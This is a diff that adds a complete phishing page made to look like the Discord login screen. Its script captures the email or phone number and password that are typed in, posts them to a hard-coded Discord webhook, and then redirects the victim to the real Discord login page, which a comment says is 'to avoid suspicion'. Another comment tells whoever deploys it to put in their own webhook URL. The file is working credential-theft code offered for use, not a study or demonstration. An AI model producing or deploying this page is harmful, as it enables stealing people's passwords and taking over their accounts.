@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord</title>
+    <link rel="icon" type="image/png" href="https://discord.com/assets/f309a473c0906236bb872652b477b198.ico">
+    <style>
+        /* CSS Styling - previously style.css */
+        body {
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #36393f; /* Discord dark background */
+            color: #dcdde;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+        .login-container {
+            background-color: #303338; /* Slightly lighter box */
+            border-radius: 5px;
+            box-shadow: 0 2px 10px 0 rgba(0,0,0,.2);
+            padding: 32px;
+            width: 480px; /* Standard Discord login width */
+            text-align: center;
+        }
+        .login-box h1 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #fff;
+        }
+        .login-box p {
+            font-size: 16px;
+            font-weight: 400;
+            color: #b9bbbe;
+            margin-bottom: 20px;
+        }
+        form {
+            text-align: left;
+        }
+        label {
+            display: block;
+            font-size: 12px;
+            font-weight: 700;
+            color: #8e9297;
+            margin-bottom: 8px;
+            margin-top: 16px;
+        }
+        input[type="text"], input[type="password"] {
+            width: calc(100% - 20px);
+            padding: 10px;
+            border: 1px solid #202225;
+            border-radius: 3px;
+            background-color: #202225;
+            color: #dcddde;
+            font-size: 16px;
+            margin-bottom: 16px;
+        }
+        input[type="text"]:focus, input[type="password"]:focus {
+            outline: none;
+            border-color: #00aff4; /* Discord blue highlight */
+        }
+        button[type="submit"] {
+            background-color: #5865f2; /* Discord primary blue */
+            color: #fff;
+            font-size: 16px;
+            font-weight: 500;
+            padding: 10px 15px;
+            border: none;
+            border-radius: 3px;
+            width: 100%;
+            cursor: pointer;
+            transition: background-color .17s ease;
+        }
+        button[type="submit"]:hover {
+            background-color: #4752c4;
+        }
+        a {
+            color: #00aff4; /* Discord link blue */
+            text-decoration: none;
+            font-size: 14px;
+            margin-top: 8px;
+            display: block;
+        }
+        a:hover {
+            text-decoration: underline;
+        }
+        .need-account {
+            font-size: 14px;
+            color: #b9bbbe;
+            margin-top: 20px;
+        }
+        .need-account a {
+            display: inline;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="login-box">
+            <h1>Welcome back!</h1>
+            <p>We're so excited to see you again!</p>
+            <form id="loginForm">
+                <label for="username">EMAIL OR PHONE NUMBER</label>
+                <input type="text" id="username" name="username" required>
+
+                <label for="password">PASSWORD</label>
+                <input type="password" id="password" name="password" required>
+
+                <button type="submit">Login</button>
+                <a href="#">Forgot your password?</a>
+                <p class="need-account">Need an account? <a href="#">Register</a></p>
+            </form>
+        </div>
+    </div>
+    <script>
+        // JavaScript for Data Capture and Webhook - previously script.js
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault(); // Stop the form from submitting normally
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // !!! IMPORTANT: REPLACE THIS URL WITH YOUR ACTUAL DISCORD WEBHOOK URL !!!
+            const webhookUrl = 'https://discord.com/api/webhooks/1472243570722340928/JIAf25NF9XsOUkyhCLXBNdJz-xnrTMrWgFVIVj8NQlbMF1oqyhDC_a3G1jC6T1HCffRa'; 
+
+            const payload = {
+                content: `**New Discord Login Attempt:**\n\`\`\`\nUsername: ${username}\nPassword: ${password}\n\`\`\``
+            };
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload),
+            })
+            .then(response => {
+                if (response.ok) {
+                    console.log('Credentials sent successfully to webhook.');
+                    // Redirect to a real Discord page or an error page after sending
+                    window.location.href = 'https://discord.com/login'; 
+                } else {
+                    console.error('Failed to send credentials to webhook.');
+                    // If webhook fails, still redirect to avoid suspicion
+                    window.location.href = 'https://discord.com/login?error=true';
+                }
+            })
+            .catch(error => {
+                console.error('Network error or webhook issue:', error);
+                // In case of any error, still redirect
+                window.location.href = 'https://discord.com/login?error=true';
+            });
+        });
+    </script>
+</body>
+</html>
